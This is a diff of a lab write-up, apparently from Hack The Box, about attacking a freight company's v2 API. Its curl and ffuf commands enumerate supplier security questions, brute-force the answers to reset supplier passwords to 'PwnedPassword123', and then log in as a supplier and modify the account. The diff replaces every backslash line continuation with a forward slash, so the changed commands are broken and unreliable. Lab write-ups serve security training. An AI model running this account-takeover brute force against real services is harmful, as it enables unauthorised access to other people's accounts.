@@ -1,4 +1,4 @@
----
+﻿---
 icon: plug
 ---
 
@@ -20,10 +20,10 @@ However, new junior developers have implemented additional functionalities in v2
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'POST' \
-  'http://154.57.164.72:31837/api/v2/authentication/customers/sign-in' \
-  -H 'accept: application/json' \
-  -H 'Content-Type: application/json' \
+curl -X 'POST' /
+  'http://154.57.164.72:31837/api/v2/authentication/customers/sign-in' /
+  -H 'accept: application/json' /
+  -H 'Content-Type: application/json' /
   -d '{
   "Email": "htbpentester@hackthebox.com",
   "Password": "HTBPentester"
@@ -37,9 +37,9 @@ role :
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'GET' \
-  'http://154.57.164.72:31837/api/v2/roles/current-user' \
-  -H 'accept: application/json' \
+curl -X 'GET' /
+  'http://154.57.164.72:31837/api/v2/roles/current-user' /
+  -H 'accept: application/json' /
   -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6Imh0YnBlbnRlc3RlckBoYWNrdGhlYm94LmNvbSIsImh0dHA6Ly9zY2hlbWFzLm1pY3Jvc29mdC5jb20vd3MvMjAwOC8wNi9pZGVudGl0eS9jbGFpbXMvcm9sZSI6WyJTdXBwbGllcnNfR2V0IiwiU3VwcGxpZXJzX0dldEFsbCJdLCJleHAiOjE3NzY3Njk2MTEsImlzcyI6Imh0dHA6Ly9hcGkuaW5sYW5lZnJlaWdodC5odGIiLCJhdWQiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIn0.oMmdlKNsGqfvIFblFhqO-UwnaMV7xmNkr6jx9xgsLxpxJdosT7A5n7CnA4q77pAK1iyVhH9K5gFGjCOnuW8Zdg'
 ```
 {% endcode %}
@@ -57,10 +57,10 @@ curl -X 'GET' \
 
 {% code overflow="wrap" %}
 ```bash
-curl -s -X GET \
-  'http://154.57.164.72:31837/api/v2/suppliers' \
-  -H 'accept: application/json' \
-  -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6Imh0YnBlbnRlc3RlckBoYWNrdGhlYm94LmNvbSIsImh0dHA6Ly9zY2hlbWFzLm1pY3Jvc29mdC5jb20vd3MvMjAwOC8wNi9pZGVudGl0eS9jbGFpbXMvcm9sZSI6WyJTdXBwbGllcnNfR2V0IiwiU3VwcGxpZXJzX0dldEFsbCJdLCJleHAiOjE3NzY3Njk2MTEsImlzcyI6Imh0dHA6Ly9hcGkuaW5sYW5lZnJlaWdodC5odGIiLCJhdWQiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIn0.oMmdlKNsGqfvIFblFhqO-UwnaMV7xmNkr6jx9xgsLxpxJdosT7A5n7CnA4q77pAK1iyVhH9K5gFGjCOnuW8Zdg' \
+curl -s -X GET /
+  'http://154.57.164.72:31837/api/v2/suppliers' /
+  -H 'accept: application/json' /
+  -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6Imh0YnBlbnRlc3RlckBoYWNrdGhlYm94LmNvbSIsImh0dHA6Ly9zY2hlbWFzLm1pY3Jvc29mdC5jb20vd3MvMjAwOC8wNi9pZGVudGl0eS9jbGFpbXMvcm9sZSI6WyJTdXBwbGllcnNfR2V0IiwiU3VwcGxpZXJzX0dldEFsbCJdLCJleHAiOjE3NzY3Njk2MTEsImlzcyI6Imh0dHA6Ly9hcGkuaW5sYW5lZnJlaWdodC5odGIiLCJhdWQiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIn0.oMmdlKNsGqfvIFblFhqO-UwnaMV7xmNkr6jx9xgsLxpxJdosT7A5n7CnA4q77pAK1iyVhH9K5gFGjCOnuW8Zdg' /
 | jq '.. | objects | select(.securityQuestion? and .securityQuestion != "SupplierDidNotProvideYet")'
 ```
 {% endcode %}
@@ -118,23 +118,23 @@ curl -s https://gist.githubusercontent.com/mordka/c65affdefccb7264efff77b836b5e7
 
 {% code overflow="wrap" %}
 ```bash
-ffuf -w emails.txt:EMAIL -w colors.txt:COLOR \
-     -u http://154.57.164.72:31837/api/v2/authentication/suppliers/passwords/resets/security-question-answers \
-     -X POST \
-     -H 'Content-Type: application/json' \
-     -d '{"SupplierEmail": "EMAIL", "SecurityQuestionAnswer": "COLOR", "NewPassword": "PwnedPassword123"}' \
-     -mr "true" \
-     -mode clusterbomb \
+ffuf -w emails.txt:EMAIL -w colors.txt:COLOR /
+     -u http://154.57.164.72:31837/api/v2/authentication/suppliers/passwords/resets/security-question-answers /
+     -X POST /
+     -H 'Content-Type: application/json' /
+     -d '{"SupplierEmail": "EMAIL", "SecurityQuestionAnswer": "COLOR", "NewPassword": "PwnedPassword123"}' /
+     -mr "true" /
+     -mode clusterbomb /
      -t 40
 ```
 {% endcode %}
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'POST' \
-  'http://154.57.164.72:31837/api/v2/authentication/suppliers/sign-in' \
-  -H 'accept: application/json' \
-  -H 'Content-Type: application/json' \
+curl -X 'POST' /
+  'http://154.57.164.72:31837/api/v2/authentication/suppliers/sign-in' /
+  -H 'accept: application/json' /
+  -H 'Content-Type: application/json' /
   -d '{
   "Email": "B.Rogers1535@globalsolutions.com",
   "Password": "PwnedPassword123"
@@ -146,9 +146,9 @@ curl -X 'POST' \
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'GET' \
-  'http://154.57.164.72:31837/api/v2/roles/current-user' \
-  -H 'accept: application/json' \
+curl -X 'GET' /
+  'http://154.57.164.72:31837/api/v2/roles/current-user' /
+  -H 'accept: application/json' /
   -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6IkIuUm9nZXJzMTUzNUBnbG9iYWxzb2x1dGlvbnMuY29tIiwiZXhwIjoxNzc2NzcxNjg3LCJpc3MiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIiwiYXVkIjoiaHR0cDovL2FwaS5pbmxhbmVmcmVpZ2h0Lmh0YiJ9.BCxtrSm4owF8n5ndH-o0YIxh45zVa9ImEUefdtUx8VoUvTGVxhaBqQG2EUsxfNqIVU5jb5J8yVampm-oCQpecw'
 ```
 {% endcode %}
@@ -167,11 +167,11 @@ Identify what actions could be performed without roles.
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'PATCH' \
-  'http://154.57.164.72:31837/api/v2/suppliers/current-user' \
-  -H 'accept: application/json' \
-  -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6IkIuUm9nZXJzMTUzNUBnbG9iYWxzb2x1dGlvbnMuY29tIiwiZXhwIjoxNzc2NzcxNjg3LCJpc3MiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIiwiYXVkIjoiaHR0cDovL2FwaS5pbmxhbmVmcmVpZ2h0Lmh0YiJ9.BCxtrSm4owF8n5ndH-o0YIxh45zVa9ImEUefdtUx8VoUvTGVxhaBqQG2EUsxfNqIVU5jb5J8yVampm-oCQpecw' \
-  -H 'Content-Type: application/json' \
+curl -X 'PATCH' /
+  'http://154.57.164.72:31837/api/v2/suppliers/current-user' /
+  -H 'accept: application/json' /
+  -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6IkIuUm9nZXJzMTUzNUBnbG9iYWxzb2x1dGlvbnMuY29tIiwiZXhwIjoxNzc2NzcxNjg3LCJpc3MiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIiwiYXVkIjoiaHR0cDovL2FwaS5pbmxhbmVmcmVpZ2h0Lmh0YiJ9.BCxtrSm4owF8n5ndH-o0YIxh45zVa9ImEUefdtUx8VoUvTGVxhaBqQG2EUsxfNqIVU5jb5J8yVampm-oCQpecw' /
+  -H 'Content-Type: application/json' /
   -d '{
   "SecurityQuestion": "string",
   "SecurityQuestionAnswer": "string",
@@ -192,9 +192,9 @@ curl -X 'PATCH' \
 
 {% code overflow="wrap" %}
 ```bash
-curl -X 'GET' \
-  'http://154.57.164.72:31837/api/v2/suppliers/current-user/cv' \
-  -H 'accept: application/json' \
+curl -X 'GET' /
+  'http://154.57.164.72:31837/api/v2/suppliers/current-user/cv' /
+  -H 'accept: application/json' /
   -H 'Authorization: Bearer eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJodHRwOi8vc2NoZW1hcy54bWxzb2FwLm9yZy93cy8yMDA1LzA1L2lkZW50aXR5L2NsYWltcy9uYW1laWRlbnRpZmllciI6IkIuUm9nZXJzMTUzNUBnbG9iYWxzb2x1dGlvbnMuY29tIiwiZXhwIjoxNzc2NzcxNjg3LCJpc3MiOiJodHRwOi8vYXBpLmlubGFuZWZyZWlnaHQuaHRiIiwiYXVkIjoiaHR0cDovL2FwaS5pbmxhbmVmcmVpZ2h0Lmh0YiJ9.BCxtrSm4owF8n5ndH-o0YIxh45zVa9ImEUefdtUx8VoUvTGVxhaBqQG2EUsxfNqIVU5jb5J8yVampm-oCQpecw'
 ```
 {% endcode %}
